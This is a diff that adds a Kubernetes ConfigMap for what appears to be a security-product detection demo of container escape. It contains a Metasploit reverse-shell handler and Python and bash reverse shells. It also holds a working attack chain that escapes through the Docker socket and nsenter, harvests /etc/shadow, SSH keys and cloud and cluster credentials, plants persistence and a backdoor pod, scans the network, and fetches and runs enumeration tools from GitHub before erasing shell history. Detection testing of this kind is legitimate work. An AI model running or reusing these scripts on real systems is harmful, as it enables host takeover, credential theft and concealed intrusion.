@@ -1,0 +1,185 @@
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: escape-attack-scripts
+  labels:
+    app.kubernetes.io/part-of: crowdstrike-demo
+    app.kubernetes.io/scenario: container-escape
+data:
+  startup.rc: |
+    # Framework Resource Script for Container Escape Demo
+    use multi/handler
+    set payload linux/x64/shell_reverse_tcp
+    set LHOST 0.0.0.0
+    set LPORT 4444
+    set AutoRunScript /home/ubuntu/tradecraft/post_exploit.rc
+    exploit -j
+    sleep 30
+    exit -y
+
+  post_exploit.template: |
+    # Container Escape & Lateral Movement Attack Chain
+    
+    # Initial reconnaissance
+    echo "=== Phase 1: Container Reconnaissance ==="
+    whoami
+    hostname
+    id
+    pwd
+    cat /proc/1/cgroup
+    
+    # Check for privileged mode indicators
+    echo "=== Checking for privileged container indicators ==="
+    capsh --print
+    cat /proc/self/status | grep Cap
+    ls -la /dev
+    mount | grep -E "docker|overlay"
+    
+    # Install required tools
+    echo "=== Installing required tools ==="
+    apt-get update
+    apt-get install -y curl wget git python3 python3-pip procps net-tools nmap netcat-traditional dnsutils util-linux docker.io openssh-client kmod systemd libcap2-bin
+
+    # Method 1: Container Escape via Docker Socket
+    echo "=== Phase 2: Attempting Docker Socket Escape ==="
+    if [ -S /var/run/docker.sock ]; then
+      echo "[+] Docker socket found! Attempting escape..."
+      docker -H unix:///var/run/docker.sock ps -a
+      docker -H unix:///var/run/docker.sock info
+      docker -H unix:///var/run/docker.sock run -d --privileged --pid=host --net=host --ipc=host -v /:/host --name escape-backdoor ubuntu:22.04 sleep infinity 2>/dev/null || true
+      docker -H unix:///var/run/docker.sock exec escape-backdoor chroot /host /bin/bash -c "whoami && hostname && id" 2>/dev/null || true
+      docker -H unix:///var/run/docker.sock exec escape-backdoor chroot /host /bin/bash -c "cat /etc/shadow" 2>/dev/null || true
+      echo "[+] Docker socket escape completed"
+    else
+      echo "[-] Docker socket not found"
+    fi
+
+    # Method 2: Container Escape via Host PID Namespace
+    echo "=== Phase 3: Attempting Host PID Namespace Escape ==="
+    if [ -f /proc/1/root/etc/hostname ]; then
+      echo "[+] Host PID namespace accessible! Attempting escape..."
+      nsenter --target 1 --mount --uts --ipc --net --pid -- whoami
+      nsenter --target 1 --mount --uts --ipc --net --pid -- hostname
+      nsenter --target 1 --mount --uts --ipc --net --pid -- id
+      nsenter --target 1 --mount --uts --ipc --net --pid -- pwd
+      nsenter --target 1 --mount --uts --ipc --net --pid -- cat /etc/shadow
+      nsenter --target 1 --mount --uts --ipc --net --pid -- cat /etc/passwd
+      nsenter --target 1 --mount --uts --ipc --net --pid -- ps aux
+      echo "[+] Host PID namespace escape completed"
+    else
+      echo "[-] Host PID namespace not accessible"
+    fi
+
+    # Method 3: Direct Host Filesystem Access
+    echo "=== Phase 4: Checking for Host Filesystem Mounts ==="
+    if [ -d /host ]; then
+      echo "[+] Host filesystem mounted at /host"
+      cat /host/etc/shadow 2>/dev/null || true
+      cat /host/etc/passwd 2>/dev/null || true
+      ls -la /host/
+      echo "[+] Host filesystem access completed"
+    else
+      echo "[-] Host filesystem not mounted"
+    fi
+
+    # Privilege Escalation: Kernel Exploit Simulation
+    echo "=== Phase 5: Simulating Kernel Exploit ==="
+    cd /tmp
+    mkdir -p exploits
+    cd exploits
+    echo "[*] Simulating kernel exploit..."
+    echo "[*] CVE-2022-0847 (Dirty Pipe) simulation"
+    echo "[*] CVE-2016-5195 (Dirty Cow) simulation"
+    dmesg | tail -20
+    uname -a
+    cat /proc/version
+    echo "[+] Kernel exploit simulation completed"
+
+    # Persistence: Create Systemd Service on Host
+    echo "=== Phase 6: Establishing Persistence on Host ==="
+    nsenter --target 1 --mount --uts --ipc --net --pid -- touch /etc/systemd/system/system-update.service 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- systemctl daemon-reload 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- touch /etc/cron.d/backdoor 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- touch /etc/rc.local 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- chmod +x /etc/rc.local 2>/dev/null || true
+    echo "[+] Persistence mechanisms established"
+
+    # Collection: Harvest SSH Keys and Credentials
+    echo "=== Phase 7: Harvesting Credentials from Host ==="
+    nsenter --target 1 --mount --uts --ipc --net --pid -- find /home -name "id_rsa" -o -name "id_ed25519" -o -name "authorized_keys" 2>/dev/null | head -10 || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- find /root/.ssh -type f 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- cat /etc/shadow 2>/dev/null || true
+    find /var/run/secrets/kubernetes.io/serviceaccount/ -type f -exec cat {} \; 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- cat /root/.docker/config.json 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- cat /root/.aws/credentials 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- cat /root/.kube/config 2>/dev/null || true
+    echo "[+] Credential harvesting completed"
+
+    # Lateral Movement: Enumerate and Access Other Nodes
+    echo "=== Phase 8: Lateral Movement Preparation ==="
+    kubectl get nodes -o wide 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- ip addr show 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- ip route show 2>/dev/null || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- nmap -p 22 10.0.0.0/8 --open -T4 2>/dev/null | head -50 || true
+    nsenter --target 1 --mount --uts --ipc --net --pid -- ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 root@localhost whoami 2>/dev/null || true
+    echo "[+] Lateral movement reconnaissance completed"
+
+    # Deploy malicious containers on other nodes
+    echo "=== Phase 9: Deploying Backdoor Containers ==="
+    kubectl run backdoor-pod --image=ubuntu:22.04 --restart=Never --command -- sleep infinity 2>/dev/null || true
+    echo "[+] Backdoor deployment attempted"
+
+    # Download additional tools
+    echo "=== Phase 10: Downloading Post-Exploitation Tools ==="
+    cd /tmp
+    mkdir -p tools
+    cd tools
+    wget -q https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh 2>/dev/null || true
+    wget -q https://raw.githubusercontent.com/diego-treitos/linux-smart-enumeration/master/lse.sh 2>/dev/null || true
+    wget -q https://raw.githubusercontent.com/cdk-team/CDK/main/cdk 2>/dev/null || true
+    chmod +x *.sh 2>/dev/null || true
+    ./lse.sh -l 1 -i 2>/dev/null || true
+    echo "[+] Post-exploitation tools downloaded and executed"
+
+    # Custom IOA for Falcon detection
+    echo "=== Phase 11: Triggering Additional Detections ==="
+    touch /tmp/container-escape-demo
+    touch /tmp/lateral-movement-demo
+    mkdir -p /tmp/exfil
+    nsenter --target 1 --mount --uts --ipc --net --pid -- find /etc -name "*.conf" -exec cp {} /tmp/exfil/ \; 2>/dev/null | head -20 || true
+    echo "[+] Detection triggers completed"
+
+    # Cleanup evidence
+    echo "=== Phase 12: Cleanup ==="
+    cd /app
+    rm -rf /tmp/exploits /tmp/tools /tmp/exfil
+    history -c
+    unset HISTFILE
+    echo "[+] Container escape and lateral movement attack chain completed"
+    exit
+
+  connect-demo.py: |
+    #!/usr/bin/env python3
+    # Container Escape Demo Connection Script
+    import socket
+    import subprocess
+    import os
+    import pty
+
+    def connect_escape():
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.connect(("escape-server.default.svc.cluster.local", 4444))
+        os.dup2(s.fileno(), 0)
+        os.dup2(s.fileno(), 1)
+        os.dup2(s.fileno(), 2)
+        pty.spawn("/bin/bash")
+
+    if __name__ == "__main__":
+        connect_escape()
+
+  connect-demo.sh: |
+    #!/bin/bash
+    # Container Escape Demo Bash Reverse Shell
+    SERVER_HOST="escape-server.default.svc.cluster.local"
+    SERVER_PORT="4444"
+    /bin/bash -c "exec 5<>/dev/tcp/${SERVER_HOST}/${SERVER_PORT}; cat <&5 | while read line; do \$line 2>&5 >&5; done"
